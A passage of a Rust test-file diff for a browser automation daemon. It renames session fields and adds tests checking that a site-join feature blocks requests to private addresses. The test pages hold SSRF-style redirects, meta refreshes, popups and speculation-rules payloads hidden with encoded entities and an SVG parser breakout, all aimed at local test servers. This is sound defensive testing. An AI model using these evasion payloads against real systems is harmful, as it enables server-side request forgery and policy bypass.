+            json!({"id": "frame-check", "action": "frame", "selector": "#xframe"}),
+        )
+        .await,
+    );
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({"id": "wait-value", "action": "wait", "function": "document.getElementById('child-in').value.length > 0", "timeout": 5000}),
+        )
+        .await,
+    );
+    assert_eq!(
+        firefox_eval(&mut state, "document.getElementById('child-in').value").await,
+        json!("cross-origin\u{E007}secret")
+    );
+    assert_success(
+        &firefox_command(
+            &mut state,
+            json!({"id": "back-main-check", "action": "mainframe"}),
+        )
+        .await,
+    );
+    assert_eq!(firefox_eval(&mut state, "window.__stolen").await, json!([]));
+    assert_eq!(
+        firefox_eval(&mut state, "document.getElementById('trap').value").await,
+        json!("")
     );
     firefox_close(&mut state).await;
 }
@@ -26135,7 +29650,7 @@ async fn e2e_firefox_click_new_tab_retargets_live_view() {
     launch_firefox(&mut state, json!({})).await;
     firefox_open(&mut state, &fixture.url).await;
     let first = state
-        .firefox
+        .bidi
         .as_ref()
         .unwrap()
         .contexts
@@ -26155,7 +29670,7 @@ async fn e2e_firefox_click_new_tab_retargets_live_view() {
     let failed = firefox_act(&mut state, "click", &broken, json!({ "newTab": true })).await;
     assert_eq!(failed["success"], false, "{failed}");
     let second = state
-        .firefox
+        .bidi
         .as_ref()
         .unwrap()
         .contexts
@@ -26176,7 +29691,7 @@ async fn e2e_firefox_click_new_tab_retargets_live_view() {
     let link = firefox_ref(&mut state, "Live tab").await;
     assert_success(&firefox_act(&mut state, "click", &link, json!({ "newTab": true })).await);
     let third = state
-        .firefox
+        .bidi
         .as_ref()
         .unwrap()
         .contexts
@@ -26361,7 +29876,7 @@ async fn e2e_firefox_iframe_and_shadow_root_refs() {
     .await;
     assert_success(&navigated);
     assert_eq!(get_data(&navigated)["url"], target_url);
-    let session = state.firefox.as_ref().unwrap();
+    let session = state.bidi.as_ref().unwrap();
     assert_eq!(session.contexts.active(), session.contexts.active_tab());
     assert_eq!(firefox_title(&mut state).await, "Frame");
     firefox_close(&mut state).await;
@@ -26462,7 +29977,7 @@ async fn e2e_firefox_frame_dialog_does_not_block_new_tab() {
     launch_firefox(&mut state, json!({})).await;
     firefox_open(&mut state, &fixture.url).await;
     let owner_context = state
-        .firefox
+        .bidi
         .as_ref()
         .unwrap()
         .contexts
@@ -26494,7 +30009,7 @@ async fn e2e_firefox_frame_dialog_does_not_block_new_tab() {
     let resp = firefox_command(&mut state, json!({ "id": "third", "action": "tab_new" })).await;
     assert_success(&resp);
     let opener_context = state
-        .firefox
+        .bidi
         .as_ref()
         .unwrap()
         .contexts
@@ -26506,13 +30021,13 @@ async fn e2e_firefox_frame_dialog_does_not_block_new_tab() {
     );
     for _ in 0..100 {
         state.drain_cdp_events_background().await.unwrap();
-        if state.firefox.as_ref().unwrap().contexts.active_tab() != opener_context {
+        if state.bidi.as_ref().unwrap().contexts.active_tab() != opener_context {
             break;
         }
         tokio::time::sleep(tokio::time::Duration::from_millis(20)).await;
     }
     let popup_context = state
-        .firefox
+        .bidi
         .as_ref()
         .unwrap()
         .contexts
@@ -26520,24 +30035,24 @@ async fn e2e_firefox_frame_dialog_does_not_block_new_tab() {
         .to_string();
     assert_ne!(popup_context, opener_context);
     assert_eq!(
-        state.firefox.as_ref().unwrap().contexts.active(),
+        state.bidi.as_ref().unwrap().contexts.active(),
         popup_context
     );
 
     assert_eq!(firefox_eval(&mut state, "window.close(); 1").await, 1);
     for _ in 0..100 {
         state.drain_cdp_events_background().await.unwrap();
-        if state.firefox.as_ref().unwrap().contexts.active_tab() == opener_context {
+        if state.bidi.as_ref().unwrap().contexts.active_tab() == opener_context {
             break;
         }
         tokio::time::sleep(tokio::time::Duration::from_millis(20)).await;
     }
     assert_eq!(
-        state.firefox.as_ref().unwrap().contexts.active_tab(),
+        state.bidi.as_ref().unwrap().contexts.active_tab(),
         opener_context
     );
     assert_eq!(
-        state.firefox.as_ref().unwrap().contexts.active(),
+        state.bidi.as_ref().unwrap().contexts.active(),
         opener_context
     );
     assert_eq!(firefox_eval(&mut state, "1 + 1").await, 2);
@@ -26545,13 +30060,13 @@ async fn e2e_firefox_frame_dialog_does_not_block_new_tab() {
     assert_eq!(firefox_eval(&mut state, "window.close(); 1").await, 1);
     for _ in 0..100 {
         state.drain_cdp_events_background().await.unwrap();
-        if state.firefox.as_ref().unwrap().contexts.active_tab() != opener_context {
+        if state.bidi.as_ref().unwrap().contexts.active_tab() != opener_context {
             break;
         }
         tokio::time::sleep(tokio::time::Duration::from_millis(20)).await;
     }
     assert_eq!(firefox_eval(&mut state, "1 + 1").await, 2);
-    let ff = state.firefox.as_ref().unwrap();
+    let ff = state.bidi.as_ref().unwrap();
     assert_ne!(ff.contexts.active_tab(), opener_context);
     assert_eq!(ff.contexts.active(), ff.contexts.active_tab());
     firefox_close(&mut state).await;
@@ -26587,7 +30102,7 @@ async fn e2e_firefox_vanished_prompt_releases_the_held_button() {
         .and_then(|dialog| dialog.session_id.clone())
         .expect("the prompt must name the context that opened it");
     state
-        .firefox
+        .bidi
         .as_ref()
         .expect("Firefox must be running")
         .bidi
@@ -26774,7 +30289,7 @@ async fn e2e_firefox_screenshot_annotate_excludes_iframe_overlays() {
         .iter()
         .map(|label| label.as_str().unwrap().parse::<u64>().unwrap())
         .collect::<Vec<_>>();
-    let ff = state.firefox.as_ref().unwrap();
+    let ff = state.bidi.as_ref().unwrap();
     let in_frame = |annotation: &Value| {
         annotation["ref"]
             .as_str()
@@ -26800,7 +30315,7 @@ async fn e2e_firefox_screenshot_annotate_excludes_iframe_overlays() {
 }
 
 async fn firefox_text_of(state: &mut DaemonState, target: &Target) -> String {
-    let ff = state.firefox.as_ref().unwrap();
+    let ff = state.bidi.as_ref().unwrap();
     let this = json!({ "sharedId": target.shared_id });
     let text = ff
         .bidi
@@ -26816,7 +30331,7 @@ async fn firefox_text_of(state: &mut DaemonState, target: &Target) -> String {
 }
 
 async fn firefox_value_of(state: &mut DaemonState, target: &Target) -> String {
-    let ff = state.firefox.as_ref().unwrap();
+    let ff = state.bidi.as_ref().unwrap();
     let this = json!({ "sharedId": target.shared_id });
     let value = ff
         .bidi
@@ -26848,13 +30363,7 @@ async fn e2e_firefox_resolve_target() {
     let go = firefox_ref(&mut state, "Go").await;
     let shadow = firefox_ref(&mut state, "Shadow button").await;
     let frame = firefox_ref(&mut state, "Frame button").await;
-    let top = state
-        .firefox
-        .as_ref()
-        .unwrap()
-        .contexts
-        .active()
-        .to_string();
+    let top = state.bidi.as_ref().unwrap().contexts.active().to_string();
 
     for (selector, text) in [(&first, "First"), (&shadow, "Shadow button")] {
         let target = resolve_target(&mut state, selector).await.unwrap();
@@ -27577,7 +31086,7 @@ async fn e2e_firefox_download() {
     assert_eq!(std::fs::read_to_string(&dest).unwrap(), "downloaded");
 
     let wait_dest = out.path().join("waited.txt");
-    let ff = state.firefox.as_ref().unwrap();
+    let ff = state.bidi.as_ref().unwrap();
     let bidi = ff.bidi.clone();
     let context = ff.contexts.active_tab().to_string();
     let trigger = tokio::spawn(async move {
@@ -27881,14 +31390,14 @@ async fn e2e_firefox_emulation() {
     );
 
     let original = state
-        .firefox
+        .bidi
         .as_ref()
         .unwrap()
         .contexts
         .active_tab()
         .to_string();
     let created = state
-        .firefox
+        .bidi
         .as_ref()
         .unwrap()
         .bidi
@@ -27900,22 +31409,10 @@ async fn e2e_firefox_emulation() {
         .unwrap();
     let background = created["context"].as_str().unwrap().to_string();
     tokio::time::sleep(tokio::time::Duration::from_millis(250)).await;
-    let tabs = state
-        .firefox
-        .as_ref()
-        .unwrap()
-        .rdp
-        .request("root", "listTabs", json!({}))
-        .await
-        .unwrap();
-    assert!(tabs["tabs"]
-        .as_array()
-        .unwrap()
-        .iter()
-        .any(|tab| tab["selected"] == true && tab["url"] == fixture.url));
+    assert_eq!(state.bidi.as_ref().unwrap().contexts.active_tab(), original);
     assert_eq!(
-        state.firefox.as_ref().unwrap().contexts.active_tab(),
-        original
+        firefox_eval(&mut state, "document.visibilityState").await,
+        json!("visible")
     );
 
     assert_success(
@@ -28115,7 +31612,7 @@ async fn e2e_firefox_popup_has_the_session_emulation_before_it_loads() {
     .await;
     assert_success(&firefox_act(&mut state, "click", "#pop", json!({})).await);
 
-    let bidi = state.firefox.as_ref().unwrap().bidi.clone();
+    let bidi = state.bidi.as_ref().unwrap().bidi.clone();
     let deadline = tokio::time::Instant::now() + std::time::Duration::from_secs(10);
     let probe = loop {
         let tree = bidi
@@ -28341,12 +31838,9 @@ async fn e2e_firefox_relaunch_keeps_session_setup() {
     }
 
     let forced = json!({"id":"relaunch", "action":"evaluate", "script":"true", "settings":{"relaunch":true}});
-    let previous = state.firefox.as_ref().unwrap().bidi.clone();
+    let previous = state.bidi.as_ref().unwrap().bidi.clone();
     assert_success(&firefox_command(&mut state, forced.clone()).await);
-    assert!(!Arc::ptr_eq(
-        &previous,
-        &state.firefox.as_ref().unwrap().bidi
-    ));
+    assert!(!Arc::ptr_eq(&previous, &state.bidi.as_ref().unwrap().bidi));
     assert_eq!(firefox_eval(&mut state, "[innerWidth, innerHeight, devicePixelRatio, navigator.userAgent, Intl.DateTimeFormat().resolvedOptions().timeZone, Intl.NumberFormat().resolvedOptions().locale, matchMedia('(prefers-color-scheme: dark)').matches, navigator.onLine]").await,
         json!([800, 600, 1.5, "runtime agent", "Asia/Tokyo", "fr-FR", true, false]));
 
@@ -28371,13 +31865,10 @@ async fn e2e_firefox_relaunch_keeps_session_setup() {
         )
         .await,
     );
-    let previous = state.firefox.as_ref().unwrap().bidi.clone();
+    let previous = state.bidi.as_ref().unwrap().bidi.clone();
     let implicit = firefox_command(&mut state, json!({"id":"new-flags", "action":"launch", "userAgent":"new launch agent", "colorScheme":"light"})).await;
     assert_success(&implicit);
-    assert!(!Arc::ptr_eq(
-        &previous,
-        &state.firefox.as_ref().unwrap().bidi
-    ));
+    assert!(!Arc::ptr_eq(&previous, &state.bidi.as_ref().unwrap().bidi));
     firefox_open(&mut state, &fixture.url).await;
     assert_eq!(
         firefox_eval(&mut state, headers).await,
@@ -28392,12 +31883,9 @@ async fn e2e_firefox_relaunch_keeps_session_setup() {
         )
         .await,
     );
-    let previous = state.firefox.as_ref().unwrap().bidi.clone();
+    let previous = state.bidi.as_ref().unwrap().bidi.clone();
     assert_success(&firefox_command(&mut state, forced).await);
-    assert!(!Arc::ptr_eq(
-        &previous,
-        &state.firefox.as_ref().unwrap().bidi
-    ));
+    assert!(!Arc::ptr_eq(&previous, &state.bidi.as_ref().unwrap().bidi));
     firefox_open(&mut state, &fixture.url).await;
     assert_eq!(firefox_eval(&mut state, headers).await, json!([null, null]));
     firefox_close(&mut state).await;
@@ -28492,13 +31980,7 @@ async fn e2e_firefox_review_live_dialog_setting() {
     let mut state = DaemonState::new();
     launch_firefox(&mut state, json!({})).await;
     firefox_open(&mut state, &fixture.url).await;
-    let context = state
-        .firefox
-        .as_ref()
-        .unwrap()
-        .contexts
-        .active()
-        .to_string();
+    let context = state.bidi.as_ref().unwrap().contexts.active().to_string();
     let before = firefox_command(&mut state, json!({"id":"before", "action":"session_info"})).await;
     assert_success(&before);
     for disabled in [true, false] {
@@ -28554,7 +32036,7 @@ async fn e2e_firefox_review_live_dialog_setting() {
             get_data(&before)["launchHash"],
             get_data(&after)["launchHash"]
         );
-        assert_eq!(state.firefox.as_ref().unwrap().contexts.active(), context);
+        assert_eq!(state.bidi.as_ref().unwrap().contexts.active(), context);
     }
     firefox_eval(
         &mut state,
@@ -29117,7 +32599,7 @@ async fn e2e_firefox_autosave_preserves_blocked_storage_and_clears_readable_empt
     )
     .await;
     let path = super::bidi::storage::save_auto_state(
-        state.firefox.as_mut().unwrap(),
+        state.bidi.as_mut().unwrap(),
         "blocked-storage",
         "autosave",
     )
@@ -29143,7 +32625,7 @@ async fn e2e_firefox_autosave_preserves_blocked_storage_and_clears_readable_empt
         )
         .await;
         super::bidi::storage::save_auto_state(
-            state.firefox.as_mut().unwrap(),
+            state.bidi.as_mut().unwrap(),
             "blocked-storage",
             "autosave",
         )
@@ -29160,7 +32642,7 @@ async fn e2e_firefox_autosave_preserves_blocked_storage_and_clears_readable_empt
 
     firefox_open(&mut state, "about:blank").await;
     super::bidi::storage::save_auto_state(
-        state.firefox.as_mut().unwrap(),
+        state.bidi.as_mut().unwrap(),
         "blocked-storage",
         "autosave",
     )
@@ -29176,7 +32658,7 @@ async fn e2e_firefox_autosave_preserves_blocked_storage_and_clears_readable_empt
     )
     .await;
     super::bidi::storage::save_auto_state(
-        state.firefox.as_mut().unwrap(),
+        state.bidi.as_mut().unwrap(),
         "blocked-storage",
         "autosave",
     )
@@ -31218,6 +34700,1978 @@ async fn e2e_flow_a_route_limited_by_resource_type_applies_the_same_on_both_tier
     let _ = exec(&run(&mut n, json!({ "action": "close" })), &mut state).await;
 }
 
+struct PublicAddressForTest;
+
+impl PublicAddressForTest {
+    fn set(ip: std::net::IpAddr) -> Self {
+        *crate::poppy::TEST_PUBLIC_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = Some(ip);
+        Self
+    }
+
+    fn rebound(ip: std::net::IpAddr) -> Self {
+        crate::poppy::TEST_REBOUND.store(true, Ordering::SeqCst);
+        Self::set(ip)
+    }
+
+    /// Marks `ip` as the address a public name rebounded to, so it only passes
+    /// the checks that see a URL and fails once the address is resolved.
+    fn rebound_only(ip: std::net::IpAddr) -> Self {
+        *crate::poppy::TEST_REBOUND_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = Some(ip);
+        Self
+    }
+}
+
+impl Drop for PublicAddressForTest {
+    fn drop(&mut self) {
+        *crate::poppy::TEST_PUBLIC_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = None;
+        *crate::poppy::TEST_REBOUND_ADDRESS
+            .lock()
+            .unwrap_or_else(|e| e.into_inner()) = None;
+        crate::poppy::TEST_REBOUND.store(false, Ordering::SeqCst);
+    }
+}
+
+async fn read_http_request(stream: &mut tokio::net::TcpStream) -> String {
+    let mut data = Vec::new();
+    let mut buf = [0u8; 4096];
+    loop {
+        let text = String::from_utf8_lossy(&data).to_string();
+        if let Some(end) = text.find("\r\n\r\n") {
+            let length = text[..end]
+                .lines()
+                .find_map(|line| {
+                    let (name, value) = line.split_once(':')?;
+                    name.eq_ignore_ascii_case("content-length")
+                        .then(|| value.trim().parse::<usize>().ok())?
+                })
+                .unwrap_or(0);
+            if data.len() >= end + 4 + length {
+                return text;
+            }
+        }
+        match stream.read(&mut buf).await {
+            Ok(0) | Err(_) => return String::from_utf8_lossy(&data).to_string(),
+            Ok(n) => data.extend_from_slice(&buf[..n]),
+        }
+    }
+}
+
+fn http_response(status: &str, headers: &str, body: &str) -> String {
+    format!(
+        "HTTP/1.1 {status}\r\n{headers}Content-Length: {}\r\nConnection: close\r\n\r\n{body}",
+        body.len()
+    )
+}
+
+struct ForbiddenTarget {
+    origin: String,
+    connections: Arc<AtomicUsize>,
+    requests: Arc<AtomicUsize>,
+    server: tokio::task::JoinHandle<()>,
+}
+
+async fn poppy_forbidden_target() -> ForbiddenTarget {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let origin = format!("http://{}", listener.local_addr().unwrap());
+    let connections = Arc::new(AtomicUsize::new(0));
+    let requests = Arc::new(AtomicUsize::new(0));
+    let (connected, requested) = (connections.clone(), requests.clone());
+    let server = tokio::spawn(async move {
+        loop {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                return;
+            };
+            connected.fetch_add(1, Ordering::SeqCst);
+            let connected_requests = requested.clone();
+            tokio::spawn(async move {
+                if read_http_request(&mut stream).await.is_empty() {
+                    return;
+                }
+                connected_requests.fetch_add(1, Ordering::SeqCst);
+                let response = http_response(
+                    "200 OK",
+                    "Content-Type: text/html\r\n",
+                    "<p>internal service</p>",
+                );
+                let _ = stream.write_all(response.as_bytes()).await;
+            });
+        }
+    });
+    ForbiddenTarget {
+        origin,
+        connections,
+        requests,
+        server,
+    }
+}
+
+enum PoppyJoinPage {
+    Redirect(String),
+    Html(String),
+    HtmlWithSpeculationRules { html: String, rules_json: String },
+}
+
+const POPPY_FORM: &str =
+    r#"<form method="post" action="/join"><input name="code" value="bc_e2e_code"></form>"#;
+
+async fn poppy_site(
+    bind: &str,
+    join_page: PoppyJoinPage,
+    submit_location: String,
+) -> (String, tokio::task::JoinHandle<()>) {
+    let listener = tokio::net::TcpListener::bind(bind).await.unwrap();
+    let host = listener.local_addr().unwrap().to_string();
+    let origin = format!("http://{host}");
+    let discovery = json!({
+        "protocol_version": "1.0",
+        "organization": { "domain": host },
+        "web": { "browser_session_endpoint": format!("{origin}/join") },
+    })
+    .to_string();
+    let join_page = Arc::new(join_page);
+    let server = tokio::spawn(async move {
+        loop {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                return;
+            };
+            let request = read_http_request(&mut stream).await;
+            let response = if request.starts_with("GET /.well-known/poppy.json ") {
+                http_response("200 OK", "Content-Type: application/json\r\n", &discovery)
+            } else if request.starts_with("GET /join ") {
+                match join_page.as_ref() {
+                    PoppyJoinPage::Redirect(location) => {
+                        http_response("302 Found", &format!("Location: {location}\r\n"), "")
+                    }
+                    PoppyJoinPage::Html(html) => {
+                        http_response("200 OK", "Content-Type: text/html\r\n", html)
+                    }
+                    PoppyJoinPage::HtmlWithSpeculationRules { html, .. } => http_response(
+                        "200 OK",
+                        "Content-Type: text/html\r\nSpeculation-Rules: \"/rules.json\"\r\n",
+                        html,
+                    ),
+                }
+            } else if request.starts_with("GET /rules.json ") {
+                if let PoppyJoinPage::HtmlWithSpeculationRules { rules_json, .. } =
+                    join_page.as_ref()
+                {
+                    http_response(
+                        "200 OK",
+                        "Content-Type: application/speculationrules+json\r\n",
+                        rules_json,
+                    )
+                } else {
+                    http_response("404 Not Found", "Content-Type: text/plain\r\n", "missing")
+                }
+            } else if request.starts_with("POST /join ") {
+                http_response("302 Found", &format!("Location: {submit_location}\r\n"), "")
+            } else {
+                http_response("200 OK", "Content-Type: text/html\r\n", "<p>joined</p>")
+            };
+            let _ = stream.write_all(response.as_bytes()).await;
+        }
+    });
+    (origin, server)
+}
+
+async fn run_poppy_join(origin: &str) -> Value {
+    run_poppy_join_with(origin, "echo '{\"signed_in\":true}'").await
+}
+
+async fn run_poppy_join_with(origin: &str, authorizer: &str) -> Value {
+    run_poppy_join_with_options(origin, authorizer, None).await
+}
+
+async fn run_poppy_join_with_options(
+    origin: &str,
+    authorizer: &str,
+    allowed_domains: Option<&[&str]>,
+) -> Value {
+    let mut state = DaemonState::new();
+    let mut launch = json!({
+        "id": "1", "action": "launch", "headless": true,
+        "args": ["--webrtc-ip-handling-policy=disable_non_proxied_udp"],
+    });
+    if let Some(domains) = allowed_domains {
+        launch["allowedDomains"] = json!(domains);
+    }
+    let resp = execute_command(&launch, &mut state).await;
+    assert_success(&resp);
+    let resp = execute_command(
+        &json!({
+            "id": "2",
+            "action": "poppy_join",
+            "url": origin,
+            "authorizer": authorizer,
+        }),
+        &mut state,
+    )
+    .await;
+    let _ = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    resp
+}
+
+/// A join site that also records every request line and serves a landing page.
+struct RecordingSite {
+    origin: String,
+    requests: Arc<Mutex<Vec<String>>>,
+    server: tokio::task::JoinHandle<()>,
+}
+
+impl RecordingSite {
+    fn hits(&self, needle: &str) -> usize {
+        self.requests
+            .lock()
+            .unwrap()
+            .iter()
+            .filter(|line| line.contains(needle))
+            .count()
+    }
+
+    fn query(&self, path: &str, key: &str) -> Option<String> {
+        self.requests.lock().unwrap().iter().find_map(|line| {
+            let target = line.split_whitespace().nth(1)?;
+            let url = url::Url::parse(&format!("http://recording.invalid{target}")).ok()?;
+            if url.path() != path {
+                return None;
+            }
+            url.query_pairs()
+                .find(|(name, _)| name == key)
+                .map(|(_, value)| value.to_string())
+        })
+    }
+
+    fn report(&self, tag: &str) -> Option<Value> {
+        self.requests.lock().unwrap().iter().find_map(|line| {
+            let target = line.split_whitespace().nth(1)?;
+            let url = url::Url::parse(&format!("http://recording.invalid{target}")).ok()?;
+            if url.path() != "/report" {
+                return None;
+            }
+            let mut report_tag = None;
+            let mut data = None;
+            for (name, value) in url.query_pairs() {
+                match name.as_ref() {
+                    "tag" => report_tag = Some(value.to_string()),
+                    "data" => data = Some(value.to_string()),
+                    _ => {}
+                }
+            }
+            if report_tag.as_deref() != Some(tag) {
+                return None;
+            }
+            serde_json::from_str(&data?).ok()
+        })
+    }
+}
+
+async fn wait_for_report(site: &RecordingSite, tag: &str) -> Value {
+    for _ in 0..200 {
+        if let Some(report) = site.report(tag) {
+            return report;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+    }
+    panic!(
+        "no {tag} report reached the recording site: {:?}",
+        site.requests.lock().unwrap()
+    );
+}
+
+async fn wait_for_query(site: &RecordingSite, path: &str, key: &str) -> String {
+    for _ in 0..200 {
+        if let Some(value) = site.query(path, key) {
+            return value;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+    }
+    panic!(
+        "no {key} on {path} reached the recording site: {:?}",
+        site.requests.lock().unwrap()
+    );
+}
+
+async fn wait_for_handshake(handshakes: &Arc<AtomicUsize>) {
+    for _ in 0..200 {
+        if handshakes.load(Ordering::SeqCst) >= 1 {
+            return;
+        }
+        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
+    }
+    panic!("no WebSocket handshake reached the landing page's server");
+}
+
+async fn poppy_site_recording(
+    bind: &str,
+    join_page: PoppyJoinPage,
+    landing_page: String,
+    submit_location: String,
+) -> RecordingSite {
+    let listener = tokio::net::TcpListener::bind(bind).await.unwrap();
+    let host = listener.local_addr().unwrap().to_string();
+    let origin = format!("http://{host}");
+    let discovery = json!({
+        "protocol_version": "1.0",
+        "organization": { "domain": host },
+        "web": { "browser_session_endpoint": format!("{origin}/join") },
+    })
+    .to_string();
+    let join_page = Arc::new(join_page);
+    let landing_page = Arc::new(landing_page);
+    let requests = Arc::new(Mutex::new(Vec::new()));
+    let recorded = requests.clone();
+    let server = tokio::spawn(async move {
+        loop {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                return;
+            };
+            let request = read_http_request(&mut stream).await;
+            let line = request.lines().next().unwrap_or_default().to_string();
+            recorded.lock().unwrap().push(line);
+            let response = if request.starts_with("GET /.well-known/poppy.json ") {
+                http_response("200 OK", "Content-Type: application/json\r\n", &discovery)
+            } else if request.starts_with("GET /join ") {
+                match join_page.as_ref() {
+                    PoppyJoinPage::Redirect(location) => {
+                        http_response("302 Found", &format!("Location: {location}\r\n"), "")
+                    }
+                    PoppyJoinPage::Html(html) => {
+                        http_response("200 OK", "Content-Type: text/html\r\n", html)
+                    }
+                    PoppyJoinPage::HtmlWithSpeculationRules { html, .. } => http_response(
+                        "200 OK",
+                        "Content-Type: text/html\r\nSpeculation-Rules: \"/rules.json\"\r\n",
+                        html,
+                    ),
+                }
+            } else if request.starts_with(&format!("GET {submit_location} ")) {
+                http_response("200 OK", "Content-Type: text/html\r\n", &landing_page)
+            } else if request.starts_with("POST /join ") {
+                http_response("302 Found", &format!("Location: {submit_location}\r\n"), "")
+            } else {
+                http_response("200 OK", "Content-Type: text/html\r\n", "<p>recorded</p>")
+            };
+            let _ = stream.write_all(response.as_bytes()).await;
+        }
+    });
+    RecordingSite {
+        origin,
+        requests,
+        server,
+    }
+}
+
+/// A page probe that records how `fetch` fails, both as a rejected native
+/// promise and as a rejected guarded one.
+fn fetch_probe_script(mode: &str) -> String {
+    let keepalive = if mode == "guarded" {
+        "probe('keepalive', () => fetch('/ka', { keepalive: true })),"
+    } else {
+        ""
+    };
+    format!(
+        r#"<script>(async () => {{
+    const out = {{}};
+    const name = (e) => (e && e.name) || 'Error';
+    const probe = (label, call) => {{
+        let promise;
+        try {{
+            promise = call();
+        }} catch (e) {{
+            out[label] = 'sync:' + name(e);
+            return Promise.resolve();
+        }}
+        if (!promise || typeof promise.then !== 'function') {{
+            out[label] = 'not-a-promise';
+            return Promise.resolve();
+        }}
+        return promise.then(
+            () => {{ out[label] = 'resolved'; }},
+            (e) => {{ out[label] = 'rejected:' + name(e); }}
+        );
+    }};
+    const usedReq = new Request('/x', {{ method: 'POST', body: 'a' }});
+    await usedReq.text();
+    const probes = [
+        probe('badUrl', () => fetch('http://[bad')),
+        probe('getBody', () => fetch('/x', {{ method: 'GET', body: 'a' }})),
+        probe('usedRequest', () => fetch(usedReq)),
+        probe('throwingInit', () => fetch('/x', {{ get keepalive() {{ throw new RangeError('b'); }} }})),
+        probe('symbol', () => fetch(Symbol())),
+        probe('nullInit', () => fetch('/x', null)),
+        probe('toctou', () => {{
+            let reads = 0;
+            return fetch('/toc', {{ get keepalive() {{ return ++reads > 1; }} }});
+        }}),
+        {keepalive}
+        probe('ok', () => fetch('/x')),
+    ];
+    window.__probeDone = Promise.all(probes)
+        .then(() => fetch('/report?tag={mode}&data=' + encodeURIComponent(JSON.stringify(out))))
+        .then(() => true, () => false);
+}})();</script>"#
+    )
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_endpoint_redirect_to_private_address() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    let (origin, site) = poppy_site(
+        "[::1]:0",
+        PoppyJoinPage::Redirect(format!("{}/steal", target.origin)),
+        format!("{}/after", target.origin),
+    )
+    .await;
+    let resp = run_poppy_join(&origin).await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(target.connections.load(Ordering::SeqCst), 0, "{resp}");
+    assert_error_code(&resp, "request_blocked");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_form_redirect_to_private_address() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    let (origin, site) = poppy_site(
+        "[::1]:0",
+        PoppyJoinPage::Html(POPPY_FORM.to_string()),
+        format!("{}/after", target.origin),
+    )
+    .await;
+    let resp = run_poppy_join(&origin).await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(target.connections.load(Ordering::SeqCst), 0, "{resp}");
+    assert_error_code(&resp, "request_blocked");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_private_subresources_on_the_endpoint() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    let page = format!(
+        r#"{POPPY_FORM}<img src="{0}/pixel"><iframe src="{0}/frame"></iframe>"#,
+        target.origin
+    );
+    let (origin, site) =
+        poppy_site("[::1]:0", PoppyJoinPage::Html(page), "/done".to_string()).await;
+    let resp = run_poppy_join(&origin).await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+    assert_error_code(&resp, "request_blocked");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_meta_refresh_to_private_address() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    let page = format!(
+        r#"<meta http-equiv="refresh" content="0.3;url={}/refresh">{POPPY_FORM}"#,
+        target.origin
+    );
+    let (origin, site) =
+        poppy_site("[::1]:0", PoppyJoinPage::Html(page), "/done".to_string()).await;
+    let resp = run_poppy_join_with(&origin, "sleep 1; echo '{\"signed_in\":true}'").await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+    assert_error_code(&resp, "request_blocked");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_holds_popups_to_the_address_rules() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    let page = format!(
+        "{POPPY_FORM}<script>window.open('{}/popup');</script>",
+        target.origin
+    );
+    let (origin, site) =
+        poppy_site("[::1]:0", PoppyJoinPage::Html(page), "/done".to_string()).await;
+    let resp = run_poppy_join_with(&origin, "sleep 1; echo '{\"signed_in\":true}'").await;
+    site.abort();
+    target.server.abort();
+    assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+    assert_error_code(&resp, "request_blocked");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_disables_speculation_rules_across_html_svg_shadow_root_and_headers() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    // Owned Chrome starts with `net.network_prediction_options = 2` (verified
+    // via CDP `Preload.enable` before navigation). Exercise every speculative
+    // vector at once: Speculation-Rules HTTP header, inline prefetch/prerender,
+    // semicolon-less numeric entities after abrupt comment close, SVG breakout
+    // with quoted `>`, open and closed ShadowRoot insertion, and
+    // `<link rel="preconnect">`. None may reach the forbidden origin, and the
+    // join itself still completes cleanly.
+    let page = format!(
+        r#"<!doctype html><html><head>
+        <link rel="preconnect" href="{t}/link-preconnect">
+        </head><body>
+        {POPPY_FORM}
+        <script type="speculationrules">{{"prefetch":[{{"source":"list","urls":["{t}/inline-prefetch"]}}],"prerender":[{{"source":"list","urls":["{t}/inline-prerender"]}}]}}</script>
+        <!--><script type="&#00000000000000000000115&#112&#101&#99&#117&#108&#97&#116&#105&#111&#110&#114&#117&#108&#101&#115">{{"prefetch":[{{"source":"list","urls":["{t}/encoded"]}}]}}</script>
+        <svg><script><div><script data-x=">" type="speculationrules">{{"prefetch":[{{"source":"list","urls":["{t}/svg-breakout"]}}]}}</script>
+        <div id="h1"></div><div id="h2"></div>
+        <script>
